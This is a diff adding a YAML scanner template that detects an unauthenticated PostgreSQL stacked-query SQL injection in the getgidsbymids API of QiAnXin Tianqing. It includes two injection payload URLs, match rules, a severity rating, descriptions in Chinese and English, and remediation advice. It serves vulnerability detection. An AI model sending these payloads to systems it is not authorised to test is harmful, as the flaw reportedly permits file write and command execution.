@@ -1,0 +1,67 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-tqgetgidsbymids-sqli
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/api/client/getgidsbymids?sign=6824fb5c045b6ab3062c6f3053d04dbb&t=123&mids=4131'"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "单引号触发 PostgreSQL 报错，错误码 42601 回显"
+    ExecuteCondition: ''
+  - Method: GET
+    Url: "/api/client/getgidsbymids?sign=6824fb5c045b6ab3062c6f3053d04dbb&t=123&mids=4131'))%3b+--+aw"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "堆叠注入执行成功时 reason 恢复为 success"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: "\"result\":42601,\"reason\""
+    Logic: "and"
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: "\"reason\":\"success\""
+    Logic: "and"
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 83
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '8.6'
+Fingerprint: ''
+Lang: [java]
+Tags: [sqli]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "奇安信天擎 getgidsbymids 接口 SQL注入（堆叠执行）"
+    Description: |
+      奇安信天擎 /api/client/getgidsbymids 接口的 mids 参数未过滤，支持 PostgreSQL 堆叠查询，未授权注入可写文件执行命令。
+      判定依据（双重确认）：第 1 步单引号使响应回显 PostgreSQL 语法错误码 result":42601，第 2 步以闭合括号加堆叠语句访问，reason 恢复为 success，证明语句被当作独立 SQL 执行；两步同时满足才命中。
+    Solution: |
+      升级天擎服务端；禁用堆叠查询；对 mids 参数做整数白名单校验。
+  en:
+    Name: "QiAnXin Tianqing getgidsbymids SQL Injection (Stacked)"
+    Description: |
+      The mids parameter of /api/client/getgidsbymids in QiAnXin Tianqing is unsanitized and accepts PostgreSQL stacked queries, allowing unauthenticated file write and command execution.
+      Detection (double confirmation): step 1 triggers error code result":42601 via a stray quote; step 2 with a closed bracket plus stacked statement returns reason success, proving the payload ran as an independent statement. Both must hit.
+    Solution: |
+      Upgrade the server; disable stacked queries; validate mids as an integer whitelist.
